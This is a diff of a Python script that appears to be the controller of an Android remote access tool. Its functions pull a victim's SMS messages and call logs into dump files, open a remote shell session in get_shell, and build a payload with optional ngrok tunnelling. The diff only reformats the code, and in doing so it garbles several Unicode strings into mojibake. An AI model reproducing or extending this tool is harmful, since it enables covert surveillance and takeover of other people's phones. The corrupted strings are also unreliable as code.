@@ -1,4 +1,4 @@
-#!/usr/bin/python
+﻿#!/usr/bin/python
 # -*- coding: utf-8 -*-
 
 import sys
@@ -40,7 +40,7 @@ def stdOutput(type_=None):
 
 
 def animate(message):
-    chars = "/—\\|"
+    chars = "/â€”\\|"
     for char in chars:
         sys.stdout.write("\r"+stdOutput("info")+"\033[1m"+message+"\033[31m"+char+"\033[0m")
         time.sleep(.1)
@@ -77,7 +77,7 @@ def executeCMD(command,queue):
 
 
 def getpwd(name):
-	return os.getcwd()+direc+name;
+    return os.getcwd()+direc+name;
 
 def help():
     helper="""
@@ -139,7 +139,7 @@ def readSMS(client,data):
             flag = 1
             print(stdOutput("error")+"Unable to decode the SMS\n")
     if flag == 1:
-    	os.remove(filename)
+        os.remove(filename)
 
 def getFile(filename,ext,data):
     fileData = "Dumps"+direc+filename+"."+ext
@@ -281,16 +281,16 @@ def callLogs(client):
     msg = recvall(client)
     filename = "Dumps"+direc+"Call_Logs_"+timestr+'.txt'
     if "No call logs" in msg:
-    	msg.split("\n")
-    	print(msg.replace("END123","").strip())
-    	print(" ")
+        msg.split("\n")
+        print(msg.replace("END123","").strip())
+        print(" ")
     else:
-    	with open(filename, 'w',errors="ignore", encoding="utf-8") as txt:
-    		txt.write(msg)
-    		txt.close()
-    		print(stdOutput("success")+"Succesfully Saved in \033[1m\033[32m"+getpwd(filename)+"\033[0m")
-    		if not os.path.getsize(filename):
-    			os.remove(filename)
+        with open(filename, 'w',errors="ignore", encoding="utf-8") as txt:
+            txt.write(msg)
+            txt.close()
+            print(stdOutput("success")+"Succesfully Saved in \033[1m\033[32m"+getpwd(filename)+"\033[0m")
+            if not os.path.getsize(filename):
+                os.remove(filename)
 
 def get_shell(ip,port):
     soc = socket.socket() 
@@ -341,7 +341,7 @@ def get_shell(ip,port):
             conn.send(message_to_send.encode("UTF-8"))
             if message_to_send.strip() == "exit":
                 print(" ")
-                print("\033[1m\033[32m\t (∗ ･‿･)ﾉ゛\033[0m")
+                print("\033[1m\033[32m\t (âˆ— ï½¥â€¿ï½¥)ï¾‰ã‚›\033[0m")
                 sys.exit()
             if(message_to_send.strip() == "clear"):clear()
 
@@ -399,3 +399,4 @@ def build(ip,port,output,ngrok=False,ng=None,icon=None):
     else:
         print("\r"+resOut.stderr)
         print(stdOutput("error")+"Building Failed")
+
